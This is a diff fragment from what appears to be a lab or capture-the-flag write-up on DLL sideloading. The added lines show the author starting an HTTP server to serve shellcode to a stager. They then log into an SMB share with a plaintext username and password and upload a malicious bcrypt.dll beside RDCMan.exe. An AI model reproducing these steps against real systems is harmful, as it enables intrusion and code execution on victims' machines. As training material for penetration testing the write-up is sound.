@@ -221,6 +221,28 @@ Now ill also make a file called `stager.go` this will act as my stager, it will 
 Ill also ensure the stager is named correctly
 
 ```python
-
+❯❯❯ python3 -m http.server 80                                         
+Serving HTTP on 0.0.0.0 port 80 (http://0.0.0.0:80/) ...
 ```
+
+Ill start a webserver so it can fetch the shellcode
+
+```python
+❯❯❯ smbclient //sideload.hsm/IT -U 'jade.moreno'%'Winter2026'    
+Try "help" to get a list of possible commands.
+smb: \> ls
+  .                                   D        0  Mon Jan 12 03:36:47 2026
+  ..                                DHS        0  Fri Jan  9 20:05:55 2026
+  Eula.txt                            A     7490  Wed Jan  7 20:28:49 2026
+  notes.txt                           A       72  Mon Jan 12 01:46:30 2026
+  Penetration Test Results.pdf        A   100504  Wed Apr  1 20:14:54 2026
+  RDCMan.exe                          A 68646272  Wed Jan  7 20:28:49 2026
+
+		7731967 blocks of size 4096. 1472071 blocks available
+smb: \> put bcrypt.dll 
+putting file bcrypt.dll as \bcrypt.dll (1584.7 kB/s) (average 1584.7 kB/s)
+smb: \> 
+```
+
+Then ill upload the file to the share
 
